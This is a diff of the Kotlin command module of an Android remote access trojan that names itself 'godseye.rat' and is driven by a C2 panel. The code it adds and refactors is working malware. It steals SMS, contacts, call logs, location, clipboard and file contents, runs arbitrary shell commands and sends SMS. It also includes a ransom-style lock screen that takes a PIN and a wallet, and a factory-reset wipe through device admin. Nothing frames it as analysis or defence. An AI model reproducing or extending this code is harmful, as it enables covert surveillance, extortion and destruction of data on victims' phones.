@@ -4,6 +4,8 @@ import android.content.Context
 import android.content.Intent
 import android.net.Uri
 import android.os.Build
+import android.provider.CallLog
+import android.provider.ContactsContract
 import android.provider.Settings
 import android.util.Base64
 import org.json.JSONArray
@@ -15,10 +17,9 @@ import java.io.InputStreamReader
 /**
  * Command implementations. All return JSON strings for the WS reply.
  * Base64 is android.util.Base64 (API 1+) — never java.util.Base64 (API 26+).
+ * Command names match the C2 panel exactly.
  */
 object Cmd {
-
-    // ── helpers ───────────────────────────────────────────────────────
 
     private fun ok(type: String, id: String, extra: JSONObject.() -> Unit = {}): String =
         JSONObject().put("type", type).put("id", id).apply(extra).toString()
@@ -26,9 +27,9 @@ object Cmd {
     private fun err(id: String, msg: String): String =
         JSONObject().put("type", "error").put("id", id).put("error", msg).toString()
 
-    // ── sms ───────────────────────────────────────────────────────────
+    // ── sms ────────────────────────────────────────────────────────────────
 
-    fun smsJson(ctx: Context): String {
+    fun smsJson(ctx: Context, id: String): String {
         val arr = JSONArray()
         try {
             val cur = ctx.contentResolver.query(
@@ -36,36 +37,47 @@ object Cmd {
             cur?.use {
                 while (it.moveToNext()) {
                     arr.put(JSONObject()
-                        .put("addr",  it.getString(it.getColumnIndexOrThrow("address")))
+                        .put("from",  it.getString(it.getColumnIndexOrThrow("address")))
                         .put("body",  it.getString(it.getColumnIndexOrThrow("body")))
-                        .put("date",  it.getLong(it.getColumnIndexOrThrow("date")))
+                        .put("ts",    it.getLong(it.getColumnIndexOrThrow("date")) / 1000)
                         .put("type",  it.getInt(it.getColumnIndexOrThrow("type"))))
                 }
             }
         } catch (_: Throwable) {}
-        return JSONObject().put("type", "sms").put("data", arr).toString()
+        return ok("sms", id, { put("data", arr) })
     }
 
-    // ── contacts ──────────────────────────────────────────────────────
+    fun smsSend(ctx: Context, id: String, to: String, body: String): String {
+        return try {
+            val sms = android.telephony.SmsManager.getDefault()
+            sms.sendTextMessage(to, null, body, null, null)
+            ok("ack", id)
+        } catch (t: Throwable) {
+            err(id, t.message ?: "sms_send_failed")
+        }
+    }
 
-    fun contactsJson(ctx: Context): String {
+    // ── contacts ─────────────────────────────────────────────────────────
+
+    fun contactsJson(ctx: Context, id: String): String {
         val arr = JSONArray()
         try {
             val cur = ctx.contentResolver.query(
-                ContactsContract.Contacts.CONTENT_URI, null, null, null, null)
+                ContactsContract.CommonDataKinds.Phone.CONTENT_URI, null, null, null, null)
             cur?.use {
                 while (it.moveToNext()) {
                     arr.put(JSONObject()
-                        .put("name", it.getString(it.getColumnIndexOrThrow(ContactsContract.Contacts.DISPLAY_NAME))))
+                        .put("name", it.getString(it.getColumnIndexOrThrow(ContactsContract.CommonDataKinds.Phone.DISPLAY_NAME)))
+                        .put("num",  it.getString(it.getColumnIndexOrThrow(ContactsContract.CommonDataKinds.Phone.NUMBER))))
                 }
             }
         } catch (_: Throwable) {}
-        return JSONObject().put("type", "contacts").put("data", arr).toString()
+        return ok("contacts", id, { put("data", arr) })
     }
 
-    // ── calls ─────────────────────────────────────────────────────────
+    // ── calls ────────────────────────────────────────────────────────────
 
-    fun callsJson(ctx: Context): String {
+    fun callsJson(ctx: Context, id: String): String {
         val arr = JSONArray()
         try {
             val cur = ctx.contentResolver.query(
@@ -75,175 +87,172 @@ object Cmd {
                     arr.put(JSONObject()
                         .put("num",  it.getString(it.getColumnIndexOrThrow(CallLog.Calls.NUMBER)))
                         .put("type", it.getInt(it.getColumnIndexOrThrow(CallLog.Calls.TYPE)))
-                        .put("date", it.getLong(it.getColumnIndexOrThrow(CallLog.Calls.DATE))))
+                        .put("ts",   it.getLong(it.getColumnIndexOrThrow(CallLog.Calls.DATE)) / 1000))
                 }
             }
         } catch (_: Throwable) {}
-        return JSONObject().put("type", "calls").put("data", arr).toString()
+        return ok("calls", id, { put("data", arr) })
     }
 
-    // ── location ──────────────────────────────────────────────────────
+    // ── location ─────────────────────────────────────────────────────────
 
-    fun locJson(ctx: Context): String {
+    fun locJson(ctx: Context, id: String): String {
         return try {
             val lm = ctx.getSystemService(Context.LOCATION_SERVICE) as android.location.LocationManager
             val p  = lm.getProviders(true).firstOrNull()
             val loc = p?.let { lm.getLastKnownLocation(it) }
             if (loc != null)
-                JSONObject().put("type", "loc")
-                    .put("lat", loc.latitude).put("lon", loc.longitude)
-                    .put("acc", loc.accuracy.toDouble()).toString()
+                ok("loc", id, {
+                    put("lat", loc.latitude); put("lon", loc.longitude)
+                    put("acc", loc.accuracy.toDouble())
+                })
             else
-                JSONObject().put("type", "loc").put("lat", 0).put("lon", 0).toString()
+                ok("loc", id, { put("lat", 0); put("lon", 0); put("acc", 0) })
         } catch (_: Throwable) {
-            JSONObject().put("type", "loc").put("lat", 0).put("lon", 0).toString()
+            ok("loc", id, { put("lat", 0); put("lon", 0); put("acc", 0) })
         }
     }
 
-    // ── clipboard ─────────────────────────────────────────────────────
+    // ── clipboard ────────────────────────────────────────────────────────
 
-    fun clipboard(ctx: Context): String {
+    fun clipboard(ctx: Context, id: String): String {
         return try {
             val cm = ctx.getSystemService(Context.CLIPBOARD_SERVICE) as android.content.ClipboardManager
             val txt = cm.primaryClip?.getItemAt(0)?.coerceToText(ctx)?.toString() ?: ""
-            JSONObject().put("type", "clip").put("text", txt).toString()
+            ok("clip", id, { put("data", txt) })
         } catch (_: Throwable) {
-            JSONObject().put("type", "clip").put("text", "").toString()
+            ok("clip", id, { put("data", "") })
         }
     }
 
-    fun setClipboard(ctx: Context, text: String): String {
-        return try {
-            val cm = ctx.getSystemService(Context.CLIPBOARD_SERVICE) as android.content.ClipboardManager
-            cm.setPrimaryClip(android.content.ClipData.newPlainText("ge", text))
-            JSONObject().put("type", "clip_set").put("ok", true).toString()
-        } catch (_: Throwable) {
-            JSONObject().put("type", "clip_set").put("ok", false).toString()
-        }
-    }
+    // ── files ────────────────────────────────────────────────────────────
 
-    // ── files ───────────────────────────────────────────────────────────
-
-    fun filesJson(path: String): String {
+    fun filesJson(id: String, path: String): String {
         val arr = JSONArray()
         try {
-            val dir = File(path)
-            dir.listFiles()?.forEach { f ->
+            File(path).listFiles()?.forEach { f ->
                 arr.put(JSONObject()
                     .put("name", f.name)
                     .put("dir",  f.isDirectory)
                     .put("size", f.length()))
             }
         } catch (_: Throwable) {}
-        return JSONObject().put("type", "files").put("path", path).put("data", arr).toString()
+        return ok("files", id, { put("path", path); put("data", arr) })
     }
 
-    fun treeJson(path: String, depth: Int): String {
-        val root = JSONObject().put("type", "tree").put("path", path)
-        fun walk(f: File, d: Int, parent: JSONObject) {
-            if (d < 0) return
-            f.listFiles()?.forEach { c ->
-                val node = JSONObject()
-                    .put("name", c.name)
-                    .put("dir",  c.isDirectory)
-                    .put("size", c.length())
-                if (c.isDirectory && d > 0) walk(c, d - 1, node)
-                parent.accumulate("children", node)
-            }
-        }
-        try { walk(File(path), depth, root) } catch (_: Throwable) {}
-        return root.toString()
-    }
-
-    fun readFile(path: String): String {
+    fun readFile(id: String, path: String): String {
         return try {
             val b = File(path).readBytes()
-            JSONObject().put("type", "file")
-                .put("path", path)
-                .put("b64", Base64.encodeToString(b, Base64.NO_WRAP))
-                .toString()
+            ok("read", id, {
+                put("path", path)
+                put("b64", Base64.encodeToString(b, Base64.NO_WRAP))
+            })
         } catch (t: Throwable) {
-            JSONObject().put("type", "file").put("path", path)
-                .put("error", t.message ?: "read_failed").toString()
+            err(id, t.message ?: "read_failed")
         }
     }
 
-    fun writeFile(path: String, b64: String): String {
+    fun writeFile(id: String, path: String, b64: String): String {
         return try {
             val data = Base64.decode(b64, Base64.DEFAULT)
             val f = File(path)
             f.parentFile?.mkdirs()
             f.writeBytes(data)
-            JSONObject().put("type", "write").put("path", path)
-                .put("ok", true).toString()
+            ok("ack", id)
         } catch (t: Throwable) {
-            JSONObject().put("type", "write").put("path", path)
-                .put("ok", false).put("error", t.message ?: "write_failed").toString()
+            err(id, t.message ?: "write_failed")
         }
     }
 
-    fun deleteFile(path: String): String {
+    fun deleteFile(id: String, path: String): String {
         return try {
-            val ok = File(path).delete()
-            JSONObject().put("type", "delete").put("path", path).put("ok", ok).toString()
+            File(path).delete()
+            ok("ack", id)
         } catch (t: Throwable) {
-            JSONObject().put("type", "delete").put("path", path).put("ok", false).toString()
+            err(id, t.message ?: "delete_failed")
         }
     }
 
-    // ── shell ─────────────────────────────────────────────────────────
+    // ── shell ────────────────────────────────────────────────────────────
 
-    fun shellExec(cmd: String): String {
+    fun shellExec(id: String, cmdStr: String, timeoutMs: Long): String {
         val out = StringBuilder()
         var proc: Process? = null
         try {
-            proc = Runtime.getRuntime().exec(arrayOf("sh", "-c", cmd))
+            proc = Runtime.getRuntime().exec(arrayOf("sh", "-c", cmdStr))
             val stdout = BufferedReader(InputStreamReader(proc.inputStream))
             val stderr = BufferedReader(InputStreamReader(proc.errorStream))
             val so = Thread { stdout.lines().forEach { out.append(it).append('\n') } }
             val se = Thread { stderr.lines().forEach { out.append(it).append('\n') } }
             so.start(); se.start()
-            proc.waitFor()
+            proc.waitFor(timeoutMs / 1000, java.util.concurrent.TimeUnit.SECONDS)
             so.join(2000); se.join(2000)
         } catch (t: Throwable) {
             out.append("error: ${t.message}")
         } finally {
             proc?.destroy()
         }
-        return JSONObject().put("type", "shell").put("output", out.toString()).toString()
+        return ok("shell", id, { put("stdout", out.toString()) })
     }
 
-    // ── apps ────────────────────────────────────────────────────────────
+    // ── apps ─────────────────────────────────────────────────────────────
 
-    fun appsJson(ctx: Context): String {
+    fun appsJson(ctx: Context, id: String): String {
         val arr = JSONArray()
         try {
             val pm = ctx.packageManager
             pm.getInstalledApplications(0).forEach { app ->
                 arr.put(JSONObject()
-                    .put("pkg",  app.packageName)
-                    .put("name", pm.getApplicationLabel(app).toString()))
+                    .put("pkg",   app.packageName)
+                    .put("label", pm.getApplicationLabel(app).toString())
+                    .put("sys",   (app.flags and android.content.pm.ApplicationInfo.FLAG_SYSTEM) != 0)
+                    .put("ver",   pm.getPackageInfo(app.packageName, 0).versionName ?: ""))
             }
         } catch (_: Throwable) {}
-        return JSONObject().put("type", "apps").put("data", arr).toString()
+        return ok("apps", id, { put("data", arr) })
     }
 
-    // ── device info ───────────────────────────────────────────────────
+    // ── device info ──────────────────────────────────────────────────────
 
-    fun deviceJson(ctx: Context): String {
-        return JSONObject()
-            .put("type", "device")
+    fun deviceJson(ctx: Context, id: String): String {
+        return ok("device", id, {
+            put("model",   Build.MODEL)
+            put("brand",   Build.BRAND)
+            put("android", Build.VERSION.RELEASE)
+            put("sdk",     Build.VERSION.SDK_INT)
+            put("product", Build.PRODUCT)
+        })
+    }
+
+    // ── clone (full info snapshot for panel info tab) ───────────────────
+
+    fun clone(ctx: Context, id: String): String {
+        val dev = JSONObject()
             .put("model",   Build.MODEL)
             .put("brand",   Build.BRAND)
             .put("android", Build.VERSION.RELEASE)
             .put("sdk",     Build.VERSION.SDK_INT)
             .put("product", Build.PRODUCT)
-            .toString()
+        val loc = try {
+            val lm = ctx.getSystemService(Context.LOCATION_SERVICE) as android.location.LocationManager
+            val p  = lm.getProviders(true).firstOrNull()
+            val l  = p?.let { lm.getLastKnownLocation(it) }
+            if (l != null) JSONObject().put("lat", l.latitude).put("lon", l.longitude)
+            else JSONObject().put("lat", 0).put("lon", 0)
+        } catch (_: Throwable) { JSONObject().put("lat", 0).put("lon", 0) }
+        val clip = try {
+            val cm = ctx.getSystemService(Context.CLIPBOARD_SERVICE) as android.content.ClipboardManager
+            cm.primaryClip?.getItemAt(0)?.coerceToText(ctx)?.toString() ?: ""
+        } catch (_: Throwable) { "" }
+        return ok("clone", id, {
+            put("device", dev); put("loc", loc); put("clip", clip)
+        })
     }
 
-    // ── lock / unlock ─────────────────────────────────────────────────
+    // ── lock / unlock ────────────────────────────────────────────────────
 
-    fun lock(ctx: Context, pin: String, wallet: String, contact: String, maxTries: Int): String {
+    fun lock(ctx: Context, id: String, pin: String, wallet: String,
+             contact: String, maxTries: Int): String {
         Config.lockPin  = pin
         Config.wallet   = wallet
         Config.contact  = contact
@@ -252,14 +261,31 @@ object Cmd {
             addFlags(Intent.FLAG_ACTIVITY_NEW_TASK or Intent.FLAG_ACTIVITY_CLEAR_TOP)
         }
         ctx.startActivity(i)
-        return JSONObject().put("type", "lock_started").toString()
+        return ok("ack", id)
     }
 
-    fun unlock(ctx: Context): String {
+    fun unlock(ctx: Context, id: String): String {
         Config.lockPin = ""
         LockActivity.active   = false
         LockActivity.tryCount = 0
         ctx.sendBroadcast(Intent("com.godseye.rat.FORCE_UNLOCK"))
-        return JSONObject().put("type", "lock_released").toString()
+        return ok("ack", id)
+    }
+
+    // ── factory reset ────────────────────────────────────────────────────
+
+    fun factoryReset(ctx: Context, id: String): String {
+        return try {
+            val dpm = ctx.getSystemService(Context.DEVICE_POLICY_SERVICE) as android.app.admin.DevicePolicyManager
+            val cn  = android.content.ComponentName(ctx, RatAdminReceiver::class.java)
+            if (dpm.isAdminActive(cn)) {
+                dpm.wipeData(0)
+                ok("ack", id)
+            } else {
+                err(id, "device_admin_not_active")
+            }
+        } catch (t: Throwable) {
+            err(id, t.message ?: "wipe_failed")
+        }
     }
 }
